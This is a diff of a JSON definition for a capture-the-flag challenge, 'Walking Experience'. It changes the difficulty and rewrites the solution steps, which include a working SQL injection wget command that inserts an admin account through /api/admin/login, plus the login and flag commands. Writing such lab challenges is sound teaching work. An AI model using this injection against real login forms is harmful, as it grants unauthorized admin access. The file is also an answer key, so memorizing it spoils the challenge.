@@ -9,8 +9,8 @@
     "id": "c1",
     "vm_ip": "10.10.0.101",
     "title": "Walking Experience",
-    "difficulty": "intermediate",
-    "target_minutes": 10,
+    "difficulty": "complex",
+    "target_minutes": 20,
     "design": "Three stages connect service discovery, admin login endpoint discovery and missing sql sanitization on user name. The web service runs on a port players must discover. The HTTP server on port 6546 must be discovered, the HTTP endpoint /api/admin/login must be guessed based on the common naming conventions. The user name on that page allows SQL injection, the table names and column names all follow very basic naming and can be easily guessed. The player must insert a new admin account to get into an admin session, to steal the flag. Each solver can log in independently, although they could theoretically overwrite each others admin usernames and passwords, this is won't occur if they just insert new custom usernames.",
     "description": "Walking Experience delivers a publicly accessible service, did they do their due dilligence in protecting their systems? See if you can get into their admin portal. The CVD specifies, you can add and read any data you want. However, you are not allowed to alter or remove data.",
     "solution_steps": [
@@ -25,8 +25,11 @@
         "hint": "Is there anything interesting to find in the javascript code?"
       },
       {
-        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user. The table has 3 of the most obvious aliases: users, admins, admin and the column names are called after the form names: username and password): `wget 10.10.0.101:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
-        "evidence": "`wget 10.10.0.101:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}' --save-cookies=cookies.txt --keep-session-cookies` followed by a `wget localhost:6546/api/flag --load-cookies=cookies.txt` returns the flag.",
+        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user.
+        The table has 3 of the most obvious aliases: users, admins, admin and the column names are called after the form names: username and password.
+        `wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
+        "evidence": "`wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}' --save-cookies=cookies.txt --keep-session-cookies`
+        followed by a `wget <c1-ip>:6546/api/flag --load-cookies=cookies.txt` returns the flag (the <c1-ip>:6546/#admin page also has a button to this url).",
         "hint": "How does the returned data and return code change if you try different types of input in the username form?"
       }
     ],
